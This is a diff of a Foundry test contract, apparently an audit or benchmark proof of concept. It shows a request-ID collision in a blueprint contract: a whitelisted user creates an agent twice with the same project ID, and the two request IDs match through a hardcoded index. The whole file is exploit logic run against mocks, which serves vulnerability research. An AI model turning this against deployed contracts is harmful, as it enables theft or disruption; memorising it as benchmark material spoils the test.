@@ -1,35 +1,34 @@
 // SPDX-License-Identifier: UNLICENSED
 pragma solidity ^0.8.26;
+
 import "./ExhibitHarness.sol";
-import "../MockERC20.sol";
+import "../MockERC721.sol";
 
 contract Exploit_205_L11_r1 is ExhibitHarness {
     function exploit() internal override {
         _impact("token_decimals", 18);
+        _impact("cond_victim_signature", 1);
 
         address user = address(0xBEEF);
-        _victim(user);
-        _attacker(user);
-        _protocol(address(blueprint));
-        _measureToken(address(mockToken));
+        MockERC721 nft = new MockERC721();
 
-        blueprint.addPaymentAddress(address(mockToken));
-        blueprint.setCreateAgentTokenCost(address(mockToken), 100e18);
+        blueprint.setNFTContractAddress(address(nft));
+        nft.mint(user, 1);
+        blueprint.addWhitelistAddress(user);
 
-        mockToken.mint(user, 1000e18);
+        bytes32 pid = keccak256("duplicate-whitelist-project");
+        string memory prop = "base64Proposal";
+        string memory url1 = "https://example.com/1";
+        string memory url2 = "https://example.com/2";
+
         vm.prank(user);
-        mockToken.approve(address(blueprint), type(uint256).max);
+        bytes32 req1 = blueprint.createAgentWithWhitelistUsers(pid, prop, address(0), url1, 1);
 
-        bytes32 pid = keccak256("dup-project");
-        string memory proposal = "proposal";
-        string memory serverURL = "https://app.crestal.network";
-
-        vm.startPrank(user);
-        bytes32 req1 = blueprint.createAgentWithToken(pid, proposal, address(0), serverURL, address(mockToken));
-        bytes32 req2 = blueprint.createAgentWithToken(pid, proposal, address(0), serverURL, address(mockToken));
-        vm.stopPrank();
-
-        assertEq(req1, req2, "duplicate request id");
-        assertEq(mockToken.balanceOf(user), 800e18, "user paid twice");
+        vm.prank(user);
+        try blueprint.createAgentWithWhitelistUsers(pid, prop, address(0), url2, 1) returns (bytes32 req2) {
+            assertEq(req1, req2, "requestID should collide via hardcoded index 0");
+        } catch {
+            revert("second whitelist create reverted; duplicate overwrite not reachable");
+        }
     }
 }
